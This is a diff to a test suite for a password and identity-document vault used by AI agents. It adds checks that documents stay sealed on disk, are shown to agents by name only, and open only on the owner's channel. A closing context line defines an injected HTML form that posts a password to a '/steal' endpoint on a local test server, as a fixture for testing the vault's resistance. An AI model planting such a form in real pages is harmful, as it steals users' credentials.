@@ -2,7 +2,7 @@
 //   TEST_DIR=<empty scratch folder> node test/run.mjs [--bot-check]
 import { spawn, execFileSync } from 'node:child_process';
 import { randomBytes } from 'node:crypto';
-import { readFileSync, existsSync, readdirSync, statSync, rmSync, mkdirSync } from 'node:fs';
+import { readFileSync, existsSync, readdirSync, statSync, rmSync, mkdirSync, writeFileSync } from 'node:fs';
 import net from 'node:net';
 import { join, dirname } from 'node:path';
 import { fileURLToPath } from 'node:url';
@@ -275,6 +275,76 @@ try {
   // 7h. Status says the version and how long since an agent's last command (the updater waits for a quiet moment).
   const st = await call('status');
   check('status reports version, tabs and idle seconds', typeof st.version === 'string' && Number.isInteger(st.tabs) && Number.isInteger(st.idle) && st.idle < 60, JSON.stringify(st));
+
+  // 7m. Documents (vault docs): sealed in the vault, listed to agents by name only, opened only on the owner's channel.
+  {
+    const FILES = DIR.replace(/\/?$/, '') + '-files'; mkdirSync(FILES, { recursive: true, mode: 0o700 });
+    const MARK = 'doc-marker-' + randomBytes(9).toString('hex'), NUMBER = 'ABCDE' + (1000 + Math.floor(Math.random() * 8999)) + 'F';
+    const pdf = Buffer.from(`%PDF-1.4\n% ${MARK}\n%%EOF\n`), png = Buffer.concat([Buffer.from('\x89PNG\r\n\x1a\n', 'latin1'), Buffer.from(MARK), randomBytes(2000)]);
+    writeFileSync(join(FILES, 'pan front.pdf'), pdf); writeFileSync(join(FILES, 'pan back.png'), png); writeFileSync(join(FILES, 'fake.pdf'), 'not a pdf ' + MARK);
+    const files = (...f) => execFileSync('node', [join(ROOT, 'cli/docs-files.mjs'), 'read', ...f.map(x => join(FILES, x))], { env, maxBuffer: 64 << 20 });
+    const addDoc = (name, whose, number, ...f) => admin(['docs', 'add', name, whose, '2030-03-11'], Buffer.concat([Buffer.from(number + '\n'), files(...f)]));
+    const recs = () => readdirSync(join(DIR, 'store')).filter(f => f.startsWith('rec-')).length;
+    const before = recs();
+    const added = addDoc('PAN card', 'me', NUMBER, 'pan front.pdf', 'pan back.png');
+    const again = addDoc('PAN card', 'me', NUMBER, 'pan front.pdf', 'pan back.png');   // the same name replaces it
+    addDoc('PAN card', 'GrowthX', '', 'pan front.pdf');
+    let wrongType = ''; try { files('fake.pdf'); wrongType = 'accepted'; } catch (e) { wrongType = String(e.stderr || ''); }
+    const listed = await call('docs');
+    const mine = (listed.documents || []).find(d => d.name === 'PAN card' && d.whose === 'owner');
+    let ambiguous = ''; try { admin(['docs', 'open', 'PAN card', '-']); ambiguous = 'opened'; } catch (e) { ambiguous = String(e.stderr || ''); }
+    const opened = execFileSync('node', [join(ROOT, 'cli/vault-admin.mjs'), 'docs', 'open', 'PAN card', 'me'], { env, maxBuffer: 64 << 20 });
+    const shown = execFileSync('node', [join(ROOT, 'cli/docs-files.mjs'), 'write'], { env: { ...env, VAULT_DOCS_TEST: '1', VAULT_DOCS_MINUTES: '0.03' }, input: opened }).toString();
+    ownerOut.push(shown);
+    const folder = (shown.match(/^Folder: (.+)$/m) || [])[1] || '';
+    const outFiles = folder ? readdirSync(folder).sort() : [];
+    const same = outFiles.length === 2 && readFileSync(join(folder, 'PAN card 1.pdf')).equals(pdf) && readFileSync(join(folder, 'PAN card 2.png')).equals(png);
+    const modes = folder ? (statSync(folder).mode & 0o777).toString(8) + '/' + (statSync(join(folder, outFiles[0])).mode & 0o777).toString(8) : '';
+    check('docs: saved, replaced by name, listed to agents by name only', /Saved PAN card: 2 files and its number/.test(added) && /Replaced PAN card/.test(again)
+      && listed.documents?.length === 2 && mine?.files === 2 && mine?.number_saved === true && mine?.valid_until === '2030-03-11' && /does not look like a PDF/.test(wrongType),
+      `${added.trim().slice(0, 60)}; ${listed.documents?.length} listed; wrong type: ${wrongType.trim().slice(0, 50)}`);
+    check('docs: the owner opens one, byte for byte, in a private folder; the number shows only there', same && modes === '700/600' && shown.includes('Number: ' + NUMBER) && /there are 2 called "PAN card"/.test(ambiguous),
+      `${outFiles.join(', ')}; modes ${modes}; ambiguous: ${ambiguous.trim().slice(0, 50)}`);
+    await sleep(7000);
+    check('docs: the opened copies delete themselves', !!folder && !existsSync(folder), folder);
+    let sealedHits = 0; for (const f of readdirSync(join(DIR, 'store'))) if (readFileSync(join(DIR, 'store', f)).includes(MARK) || readFileSync(join(DIR, 'store', f)).includes(NUMBER)) sealedHits++;
+    const rm1 = admin(['docs', 'remove', 'PAN card', 'GrowthX']), rm2 = admin(['docs', 'remove', 'PAN card', 'me']);
+    const after = recs(), left = (await call('docs')).documents?.length;
+    const logNow = readFileSync(join(DIR, 'log.jsonl'), 'utf8');
+    const leaks = [['replies', replies.join('\n')], ['log', logNow], ['gateway output', gwOut]].filter(([, t]) => t.includes(NUMBER) || t.includes(MARK)).map(([n]) => n);
+    check('docs: files and number sealed on disk, never in replies, log or output; remove leaves nothing', sealedHits === 0 && leaks.length === 0 && after === before && left === 0 && /Removed PAN card for GrowthX/.test(rm1) && /Removed PAN card from/.test(rm2),
+      `plain on disk: ${sealedHits}; found in: ${leaks.join(', ') || 'none'}; records ${before} -> ${after}; left ${left}`);
+    // The command's own checks (before any Touch ID), a file over 20 MB, and a broken request on the owner's channel.
+    const cli = (...a) => { try { execFileSync('node', [join(ROOT, 'cli/vault.mjs'), ...a], { env: { ...env, VAULT_APP: '' }, stdio: 'pipe' }); return 'accepted'; } catch (e) { return String(e.stderr || ''); } };
+    const forDash = cli('docs', 'add', 'PAN card', join(FILES, 'pan front.pdf'), '--for', '-');
+    const badDate = cli('docs', 'add', 'PAN card', join(FILES, 'pan front.pdf'), '--until', '2030-02-31');
+    const goodArgs = cli('docs', 'add', 'PAN card', join(FILES, 'pan front.pdf'), '--for', 'GrowthX', '--until', '2030-02-28', '--replace');   // passes the checks, then needs an installed vault
+    writeFileSync(join(FILES, 'huge.pdf'), Buffer.concat([Buffer.from('%PDF-1.4\n'), Buffer.alloc(21 << 20)]));
+    let huge = ''; try { files('huge.pdf'); huge = 'accepted'; } catch (e) { huge = String(e.stderr || ''); }
+    const raw = (sock, text) => new Promise(res => { const c = net.createConnection(sock, () => c.write(text)); const ch = []; c.on('data', d => ch.push(d)); c.on('end', () => res(Buffer.concat(ch).toString())); c.on('error', e => res('ERR ' + e.message)); setTimeout(() => { c.destroy(); res('timeout'); }, 15000); });
+    await raw(join(DIR, 'admin.sock'), 'null\n'); await raw(SOCK, 'null\n'); await raw(SOCK, '[1]\n');
+    const alive = await call('status');
+    check('docs: option checks, a file over 20 MB refused, broken requests harmless', /--for takes a company/.test(forDash) && /YYYY-MM-DD/.test(badDate) && /installed vault only/.test(goodArgs)
+      && /over 20 MB/.test(huge) && alive.documents === 0, `for -: ${forDash.split('\n')[0].slice(0, 50)}; date: ${badDate.split('\n')[0].slice(0, 40)}; huge: ${huge.trim().slice(0, 40)}; gateway: ${alive.version ? 'up' : 'DOWN'}`);
+
+    // An agent adds a new document with no Touch ID (the vault command, as an agent runs it), but can't replace one,
+    // save a number, or get anything back out.
+    const agentCli = (...a) => { try { return execFileSync('node', [join(ROOT, 'cli/vault.mjs'), ...a], { env: { ...env, VAULT_APP: '' }, stdio: 'pipe' }).toString(); } catch (e) { return 'ERR ' + String(e.stderr || ''); } };
+    const firstAdd = agentCli('docs', 'add', 'Driving licence', join(FILES, 'pan back.png'), '--until', '2028-10-12');
+    const secondAdd = agentCli('docs', 'add', 'Driving licence', join(FILES, 'pan front.pdf'));
+    const withNumber = await raw(SOCK, JSON.stringify({ cmd: 'docs', action: 'add', caller: 'test', name: 'Voter ID', whose: 'me' }) + '\n' + JSON.stringify({ number: NUMBER, files: [{ type: 'application/pdf', b64: pdf.toString('base64') }] }) + '\n');
+    const tooBig = await raw(SOCK, JSON.stringify({ cmd: 'docs', action: 'add', caller: 'test', name: 'Huge', whose: 'me' }) + '\n' + 'A'.repeat(90 << 20) + '\n');
+    const agentList = await call('docs');
+    const dl = (agentList.documents || []).find(d => d.name === 'Driving licence');
+    const opened2 = execFileSync('node', [join(ROOT, 'cli/vault-admin.mjs'), 'docs', 'open', 'Driving licence', '-'], { env, maxBuffer: 64 << 20 });
+    const back = JSON.parse(opened2.toString()).files?.[0]?.b64;
+    check('docs: an agent adds a new one with no Touch ID, and can\'t replace one or save a number', /^Saved Driving licence: 1 file/.test(firstAdd) && /already a document called "Driving licence"/.test(secondAdd)
+      && /only be saved by the owner/.test(withNumber) && /too large/.test(tooBig) && dl?.files === 1 && dl?.valid_until === '2028-10-12' && agentList.documents.length === 1
+      && Buffer.from(back || '', 'base64').equals(png) && !replies.join('\n').includes(png.toString('base64').slice(0, 40)),
+      `${firstAdd.trim().slice(0, 50)}; again: ${secondAdd.trim().slice(5, 60)}; number: ${withNumber.slice(0, 50)}; big: ${tooBig.slice(0, 30)}`);
+    admin(['docs', 'remove', 'Driving licence', 'me']);
+    rmSync(FILES, { recursive: true, force: true });
+  }
 
   // 7i. Review, 9 Dec: a page on the saved site shows injected HTML: a form that would post the password to another site.
   const injected = `<form action="http://127.0.0.1:${ports.two}/steal" method="post"><input type="email" name="email"><input type="password" name="p"><button type="submit">Go</button></form>`;
